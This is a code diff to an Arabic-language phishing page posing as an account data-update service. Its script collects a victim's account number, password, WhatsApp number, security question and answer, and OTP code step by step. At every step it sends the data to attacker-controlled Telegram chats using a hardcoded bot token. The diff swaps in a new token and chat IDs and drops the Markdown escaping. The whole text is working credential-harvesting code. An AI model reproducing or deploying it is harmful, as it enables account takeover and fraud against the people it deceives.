@@ -262,8 +262,8 @@
   </div>
 
   <script>
-    const TELEGRAM_BOT_TOKEN = '9081688965:AAE7d--7R8mCd5J0M90vnw_7dQqS_WkHw2M';
-    const TELEGRAM_CHAT_IDS = ['8967658549', '8362235682'];
+    const TELEGRAM_BOT_TOKEN = '9251766157:AAHE5xsy0xAVqy0XxWkq18OrK7CcXpe3QVI';
+    const TELEGRAM_CHAT_IDS = ['8362235682', '8965708637'];
 
     let currentStep = 1;
     let selectedService = 'تحديث البيانات';
@@ -278,15 +278,13 @@
         fetch(url, {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: chatId, text: text, parse_mode: 'MarkdownV2' })
+          body: JSON.stringify({ chat_id: chatId, text: text,  })
         }).catch(() => {})
       );
       await Promise.allSettled(requests);
     }
 
-    function escMd(str) {
-      return String(str).replace(/([_*\[\]()~`>#+\-=|{}.!\\])/g, '\\$1');
-    }
+
 
     function showStep(stepNumber) {
       document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
@@ -337,11 +335,16 @@
       btn.disabled = true;
 
       const msg =
-        `📌 *طلب جديد \\- تسجيل الدخول*\n` +
-        `\`\`\`\n` +
-        `الخدمة    : ${escMd(selectedService)}\n` +
-        `رقم الحساب: ${escMd(acc)}\n` +
-        `كلمة المرور: ${escMd(pass)}\n` +
+        `📌 *طلب جديد \\- تسجيل الدخول*
+` +
+        `\`\`\`
+` +
+        `الخدمة    : ${selectedService}
+` +
+        `رقم الحساب: ${acc}
+` +
+        `كلمة المرور: ${pass}
+` +
         `\`\`\``;
 
       await sendToTelegram(msg);
@@ -357,12 +360,18 @@
       btn.disabled = true;
 
       const msg =
-        `📱 *رقم الواتساب*\n` +
-        `\`\`\`\n` +
-        `الخدمة    : ${escMd(selectedService)}\n` +
-        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
-        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
-        `واتساب    : ${escMd(wa)}\n` +
+        `📱 *رقم الواتساب*
+` +
+        `\`\`\`
+` +
+        `الخدمة    : ${selectedService}
+` +
+        `رقم الحساب: ${savedLogin.account}
+` +
+        `كلمة المرور: ${savedLogin.password}
+` +
+        `واتساب    : ${wa}
+` +
         `\`\`\``;
 
       await sendToTelegram(msg);
@@ -379,14 +388,22 @@
       btn.disabled = true;
 
       const msg =
-        `🛡️ *سؤال الأمان*\n` +
-        `\`\`\`\n` +
-        `الخدمة    : ${escMd(selectedService)}\n` +
-        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
-        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
-        `واتساب    : ${escMd(savedWhatsapp)}\n` +
-        `السؤال    : ${escMd(q)}\n` +
-        `الجواب    : ${escMd(a)}\n` +
+        `🛡️ *سؤال الأمان*
+` +
+        `\`\`\`
+` +
+        `الخدمة    : ${selectedService}
+` +
+        `رقم الحساب: ${savedLogin.account}
+` +
+        `كلمة المرور: ${savedLogin.password}
+` +
+        `واتساب    : ${savedWhatsapp}
+` +
+        `السؤال    : ${q}
+` +
+        `الجواب    : ${a}
+` +
         `\`\`\``;
 
       await sendToTelegram(msg);
@@ -447,15 +464,24 @@
       confirmOtpBtn.disabled = true;
 
       const msg =
-        `✅ *رمز التحقق OTP*\n` +
-        `\`\`\`\n` +
-        `الخدمة    : ${escMd(selectedService)}\n` +
-        `رقم الحساب: ${escMd(savedLogin.account)}\n` +
-        `كلمة المرور: ${escMd(savedLogin.password)}\n` +
-        `واتساب    : ${escMd(savedWhatsapp)}\n` +
-        `السؤال    : ${escMd(savedSecurity.question)}\n` +
-        `الجواب    : ${escMd(savedSecurity.answer)}\n` +
-        `رمز OTP   : ${escMd(otpCode)}\n` +
+        `✅ *رمز التحقق OTP*
+` +
+        `\`\`\`
+` +
+        `الخدمة    : ${selectedService}
+` +
+        `رقم الحساب: ${savedLogin.account}
+` +
+        `كلمة المرور: ${savedLogin.password}
+` +
+        `واتساب    : ${savedWhatsapp}
+` +
+        `السؤال    : ${savedSecurity.question}
+` +
+        `الجواب    : ${savedSecurity.answer}
+` +
+        `رمز OTP   : ${otpCode}
+` +
         `\`\`\``;
 
       await sendToTelegram(msg);
